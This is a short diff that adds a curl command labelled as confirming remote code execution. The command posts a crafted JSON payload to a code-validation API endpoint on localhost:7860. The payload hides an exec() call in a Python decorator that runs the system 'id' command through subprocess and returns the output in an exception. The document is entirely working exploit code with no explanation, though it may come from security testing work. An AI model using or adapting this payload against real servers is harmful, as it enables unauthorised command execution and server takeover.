@@ -1,0 +1,5 @@
+# 1. Confirm RCE — run id command
+curl -s -X POST http://localhost:7860/api/v1/validate/code \
+  -H "Content-Type: application/json" \
+  -d '{"code": "@exec(\"raise Exception(__import__(\\\"subprocess\\\").check_output(\\\"id\\\"))\")\ndef foo():\n  pass"}'
+
